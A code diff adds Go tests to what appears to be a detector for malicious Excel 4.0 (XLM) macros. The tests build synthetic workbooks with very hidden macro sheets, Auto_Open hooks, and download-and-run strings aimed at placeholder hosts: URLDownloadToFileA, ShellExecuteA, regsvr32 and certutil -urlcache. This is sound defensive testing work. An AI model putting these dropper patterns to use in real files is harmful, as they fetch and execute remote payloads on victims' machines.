@@ -682,6 +682,290 @@ func TestOOXMLJPEGTrailingOverlayDetection(t *testing.T) {
 	}
 }
 
+func TestOLE2BIFF8XLMMacroVeryHiddenAutoOpen(t *testing.T) {
+	var wb bytes.Buffer
+	writeBIFFRecord(&wb, biffRecBOF, buildBIFF8BOF(biffVersionBIFF8, 0x0005))
+	writeBIFFRecord(&wb, biffRecBOUNDSHEET, buildBIFF8BoundSheet(0x00000100, biffVisVisible, biffSheetTypeWorksheet, "Sheet1", false))
+	writeBIFFRecord(&wb, biffRecBOUNDSHEET, buildBIFF8BoundSheet(0x00000200, biffVisVeryHidden, biffSheetTypeXLMMacro, "Macro1", false))
+	writeBIFFRecord(&wb, biffRecNAME, buildBIFF8BuiltinName(0x01, false))
+	writeBIFFRecord(&wb, biffRecSTRING, buildBIFF8XLUnicodeString(`=CALL("urlmon","URLDownloadToFileA","JJCCJJ",0,"https://example.invalid/stage.dll","C:\Users\Public\s.dll",0,0)`, false))
+	writeBIFFRecord(&wb, biffRecEOF, nil)
+
+	xlsBytes := buildNestedOLE2([]oleNode{
+		{name: "Workbook", data: wb.Bytes()},
+	})
+
+	p := writeTempFile(t, "invoice_xlm.xls", xlsBytes)
+	res, err := New().ParseWithContext(p, parsers.ParseContext{
+		EvidencePath: "Users/alice/Downloads/invoice_xlm.xls",
+	})
+	if err != nil {
+		t.Fatalf("ParseWithContext failed: %v", err)
+	}
+	if len(res.Events) != 1 {
+		t.Fatalf("got %d events, want 1", len(res.Events))
+	}
+
+	ev := res.Events[0]
+	if ev.EventType != model.EventOfficeMacro {
+		t.Errorf("EventType = %q, want %q", ev.EventType, model.EventOfficeMacro)
+	}
+	assertExtraEq(t, ev.Extra, "doc_format", "ole2")
+	assertExtraEq(t, ev.Extra, "macro_kind", "xlm_macro")
+	assertExtraEq(t, ev.Extra, "macro_type", "xlm4")
+	assertExtraEq(t, ev.Extra, "has_auto_exec", "true")
+	assertExtraEq(t, ev.Extra, "has_execution_sink", "true")
+	assertExtraEq(t, ev.Extra, "auto_exec", "Auto_Open")
+	assertExtraEq(t, ev.Extra, "auto_exec_hooks", "Auto_Open")
+	assertExtraEq(t, ev.Extra, "xlm_sheets", "Macro1")
+	assertExtraEq(t, ev.Extra, "xlm_visibility", "very_hidden")
+	assertExtraContains(t, ev.Extra, "indicators", "xlm_macro_sheet")
+	assertExtraContains(t, ev.Extra, "indicators", "very_hidden_xlm_sheet")
+	assertExtraContains(t, ev.Extra, "indicators", "xlm_auto_open")
+	assertExtraContains(t, ev.Extra, "indicators", "URLDownloadToFile")
+	assertExtraContains(t, ev.Extra, "execution_sinks", "URLDownloadToFile")
+	assertExtraContains(t, ev.Extra, "extracted_urls", "https://example.invalid/stage.dll")
+	assertExtraContains(t, ev.Extra, "urls", "https://example.invalid/stage.dll")
+}
+
+func TestOLE2BIFF8BenignWorkbookEmitsZeroEvents(t *testing.T) {
+	var wb bytes.Buffer
+	writeBIFFRecord(&wb, biffRecBOF, buildBIFF8BOF(biffVersionBIFF8, 0x0005))
+	writeBIFFRecord(&wb, biffRecBOUNDSHEET, buildBIFF8BoundSheet(0x00000100, biffVisVisible, biffSheetTypeWorksheet, "Summary", false))
+	writeBIFFRecord(&wb, biffRecBOUNDSHEET, buildBIFF8BoundSheet(0x00000200, biffVisVisible, biffSheetTypeWorksheet, "QuarterlyData", true))
+	// Benign built-in Print_Area (0x06) and benign custom defined name.
+	writeBIFFRecord(&wb, biffRecNAME, buildBIFF8BuiltinName(0x06, false))
+	writeBIFFRecord(&wb, biffRecNAME, buildBIFF8CustomName("TaxRate", false))
+	writeBIFFRecord(&wb, biffRecSST, buildBIFF8SST([]string{"Revenue", "Operating Expenses", "Net Income"}))
+	writeBIFFRecord(&wb, biffRecLABEL, buildBIFF8Label(0, 0, "Q4 Forecast", false))
+	writeBIFFRecord(&wb, biffRecEOF, nil)
+
+	xlsBytes := buildNestedOLE2([]oleNode{
+		{name: "Workbook", data: wb.Bytes()},
+	})
+
+	p := writeTempFile(t, "benign.xls", xlsBytes)
+	res, err := New().Parse(p)
+	if err != nil {
+		t.Fatalf("Parse(benign.xls) failed: %v", err)
+	}
+	if len(res.Events) != 0 {
+		t.Fatalf("benign.xls emitted %d events, want 0: %+v", len(res.Events), res.Events)
+	}
+}
+
+func TestOLE2BIFF8XLMVariantsFormulaPtgStrAndMalformedBounds(t *testing.T) {
+	// 1. UTF-16LE hidden XLM sheet + UTF-16LE built-in Auto_Open + non-builtin Auto_Close
+	//    + FORMULA PtgStr operands followed directly by printable RPN opcode 0x42 ('B').
+	var rgce bytes.Buffer
+	appendPtgStr := func(s string, utf16le bool) {
+		rgce.WriteByte(0x17) // PtgStr
+		rgce.WriteByte(byte(len(s)))
+		if utf16le {
+			rgce.WriteByte(0x01)
+			for _, u := range utf16.Encode([]rune(s)) {
+				var b [2]byte
+				binary.LittleEndian.PutUint16(b[:], u)
+				rgce.Write(b[:])
+			}
+		} else {
+			rgce.WriteByte(0x00)
+			rgce.WriteString(s)
+		}
+	}
+	appendPtgStr("ShellExecuteA", false)
+	rgce.WriteByte(0x42) // PtgFuncVar ('B' in ASCII) immediately after string
+	appendPtgStr("http://198.51.100.77/drop.dll", false)
+	rgce.WriteByte(0x42)
+	appendPtgStr("regsvr32 /s C:\\temp\\drop.dll", true)
+	rgce.WriteByte(0x42)
+
+	var wb bytes.Buffer
+	writeBIFFRecord(&wb, biffRecBOF, buildBIFF8BOF(biffVersionBIFF8, 0x0005))
+	writeBIFFRecord(&wb, biffRecBOUNDSHEET, buildBIFF8BoundSheet(0x00000100, biffVisVisible, biffSheetTypeWorksheet, "Data", false))
+	writeBIFFRecord(&wb, biffRecBOUNDSHEET, buildBIFF8BoundSheet(0x00000200, biffVisHidden, biffSheetTypeXLMMacro, "XLMHidden", true))
+	writeBIFFRecord(&wb, biffRecNAME, buildBIFF8BuiltinName(0x01, true))
+	writeBIFFRecord(&wb, biffRecNAME, buildBIFF8CustomName("Auto_Close", false))
+	writeBIFFRecord(&wb, biffRecFORMULA, buildBIFF8Formula(0, 0, rgce.Bytes()))
+	writeBIFFRecord(&wb, biffRecLABEL, buildBIFF8Label(1, 0, "certutil -urlcache -f http://198.51.100.77/stage.bin", false))
+	writeBIFFRecord(&wb, biffRecEOF, nil)
+
+	xlsBytes := buildNestedOLE2([]oleNode{
+		{name: "Workbook", data: wb.Bytes()},
+	})
+	p := writeTempFile(t, "hidden_xlm.xls", xlsBytes)
+	res, err := New().Parse(p)
+	if err != nil {
+		t.Fatalf("Parse(hidden_xlm.xls) failed: %v", err)
+	}
+	if len(res.Events) != 1 {
+		t.Fatalf("got %d events, want 1", len(res.Events))
+	}
+	ev := res.Events[0]
+	assertExtraEq(t, ev.Extra, "macro_kind", "xlm_macro")
+	assertExtraEq(t, ev.Extra, "xlm_sheets", "XLMHidden")
+	assertExtraEq(t, ev.Extra, "xlm_visibility", "hidden")
+	assertExtraEq(t, ev.Extra, "auto_exec", "Auto_Close,Auto_Open")
+	assertExtraContains(t, ev.Extra, "indicators", "xlm_macro_sheet")
+	assertExtraContains(t, ev.Extra, "indicators", "hidden_xlm_sheet")
+	assertExtraContains(t, ev.Extra, "indicators", "xlm_auto_open")
+	assertExtraContains(t, ev.Extra, "indicators", "ShellExecute")
+	assertExtraContains(t, ev.Extra, "indicators", "regsvr32")
+	assertExtraContains(t, ev.Extra, "indicators", "certutil")
+	if strings.Contains(ev.Extra["extracted_urls"], "drop.dllB") {
+		t.Errorf("PtgStr URL bled into trailing RPN opcode: %q", ev.Extra["extracted_urls"])
+	}
+	assertExtraContains(t, ev.Extra, "extracted_urls", "http://198.51.100.77/drop.dll")
+
+	// 2. Truncated/malformed BIFF8 records must never panic.
+	var bad bytes.Buffer
+	writeBIFFRecord(&bad, biffRecBOF, buildBIFF8BOF(biffVersionBIFF8, 0x0005))
+	writeBIFFRecord(&bad, biffRecBOUNDSHEET, []byte{0x00, 0x01, 0x00, 0x00, 0x02})          // < 8 bytes
+	writeBIFFRecord(&bad, biffRecBOUNDSHEET, []byte{0, 0, 0, 0, 0x02, 0x01, 0xFF, 0x01})   // cch=255 past payload
+	writeBIFFRecord(&bad, biffRecNAME, []byte{0x20, 0x00, 0x00, 0x01})                     // < 15 bytes
+	writeBIFFRecord(&bad, biffRecSST, []byte{0x01, 0x00, 0x00, 0x00, 0xFF, 0xFF, 0x00, 0x00, 0xFF, 0x00, 0x01})
+	// Trailing truncated record header claiming 0xFFFF bytes.
+	bad.Write([]byte{0x85, 0x00, 0xFF, 0xFF, 0x01, 0x02})
+
+	parsed := parseBIFFWorkbook(bad.Bytes())
+	if !parsed.isBIFF {
+		t.Fatal("expected malformed BIFF8 stream to still be recognized as BIFF")
+	}
+	if len(parsed.xlmSheets) != 1 || parsed.xlmSheets[0].visibility != "very_hidden" {
+		t.Fatalf("expected 1 very_hidden XLM sheet with fallback name, got %+v", parsed.xlmSheets)
+	}
+}
+
+func writeBIFFRecord(dst *bytes.Buffer, recType uint16, payload []byte) {
+	var hdr [4]byte
+	binary.LittleEndian.PutUint16(hdr[0:2], recType)
+	binary.LittleEndian.PutUint16(hdr[2:4], uint16(len(payload)))
+	dst.Write(hdr[:])
+	dst.Write(payload)
+}
+
+func buildBIFF8BOF(vers, dt uint16) []byte {
+	b := make([]byte, 16)
+	binary.LittleEndian.PutUint16(b[0:2], vers)
+	binary.LittleEndian.PutUint16(b[2:4], dt)
+	return b
+}
+
+func buildBIFF8BoundSheet(lbPlyPos uint32, hsState, dt byte, name string, utf16le bool) []byte {
+	var buf bytes.Buffer
+	var hdr [6]byte
+	binary.LittleEndian.PutUint32(hdr[0:4], lbPlyPos)
+	hdr[4] = hsState & 0x03
+	hdr[5] = dt
+	buf.Write(hdr[:])
+	if utf16le {
+		units := utf16.Encode([]rune(name))
+		buf.WriteByte(byte(len(units)))
+		buf.WriteByte(0x01)
+		for _, u := range units {
+			var ub [2]byte
+			binary.LittleEndian.PutUint16(ub[:], u)
+			buf.Write(ub[:])
+		}
+	} else {
+		buf.WriteByte(byte(len(name)))
+		buf.WriteByte(0x00)
+		buf.WriteString(name)
+	}
+	return buf.Bytes()
+}
+
+func buildBIFF8BuiltinName(code byte, utf16le bool) []byte {
+	var buf bytes.Buffer
+	hdr := make([]byte, 14)
+	binary.LittleEndian.PutUint16(hdr[0:2], 0x0020) // fBuiltin
+	hdr[3] = 1                                      // cch = 1
+	buf.Write(hdr)
+	if utf16le {
+		buf.WriteByte(0x01)
+		buf.WriteByte(code)
+		buf.WriteByte(0x00)
+	} else {
+		buf.WriteByte(0x00)
+		buf.WriteByte(code)
+	}
+	return buf.Bytes()
+}
+
+func buildBIFF8CustomName(name string, utf16le bool) []byte {
+	var buf bytes.Buffer
+	hdr := make([]byte, 14)
+	if utf16le {
+		units := utf16.Encode([]rune(name))
+		hdr[3] = byte(len(units))
+		buf.Write(hdr)
+		buf.WriteByte(0x01)
+		for _, u := range units {
+			var ub [2]byte
+			binary.LittleEndian.PutUint16(ub[:], u)
+			buf.Write(ub[:])
+		}
+	} else {
+		hdr[3] = byte(len(name))
+		buf.Write(hdr)
+		buf.WriteByte(0x00)
+		buf.WriteString(name)
+	}
+	return buf.Bytes()
+}
+
+func buildBIFF8XLUnicodeString(s string, utf16le bool) []byte {
+	var buf bytes.Buffer
+	var cch [2]byte
+	if utf16le {
+		units := utf16.Encode([]rune(s))
+		binary.LittleEndian.PutUint16(cch[:], uint16(len(units)))
+		buf.Write(cch[:])
+		buf.WriteByte(0x01)
+		for _, u := range units {
+			var ub [2]byte
+			binary.LittleEndian.PutUint16(ub[:], u)
+			buf.Write(ub[:])
+		}
+	} else {
+		binary.LittleEndian.PutUint16(cch[:], uint16(len(s)))
+		buf.Write(cch[:])
+		buf.WriteByte(0x00)
+		buf.WriteString(s)
+	}
+	return buf.Bytes()
+}
+
+func buildBIFF8SST(strs []string) []byte {
+	var buf bytes.Buffer
+	var hdr [8]byte
+	binary.LittleEndian.PutUint32(hdr[0:4], uint32(len(strs)))
+	binary.LittleEndian.PutUint32(hdr[4:8], uint32(len(strs)))
+	buf.Write(hdr[:])
+	for _, s := range strs {
+		buf.Write(buildBIFF8XLUnicodeString(s, false))
+	}
+	return buf.Bytes()
+}
+
+func buildBIFF8Label(row, col uint16, s string, utf16le bool) []byte {
+	var buf bytes.Buffer
+	var hdr [6]byte
+	binary.LittleEndian.PutUint16(hdr[0:2], row)
+	binary.LittleEndian.PutUint16(hdr[2:4], col)
+	buf.Write(hdr[:])
+	buf.Write(buildBIFF8XLUnicodeString(s, utf16le))
+	return buf.Bytes()
+}
+
+func buildBIFF8Formula(row, col uint16, rgce []byte) []byte {
+	hdr := make([]byte, 22)
+	binary.LittleEndian.PutUint16(hdr[0:2], row)
+	binary.LittleEndian.PutUint16(hdr[2:4], col)
+	binary.LittleEndian.PutUint16(hdr[20:22], uint16(len(rgce)))
+	return append(hdr, rgce...)
+}
+
 // ---------------- Test Helpers ----------------
 
 func writeTempFile(t *testing.T, name string, data []byte) string {
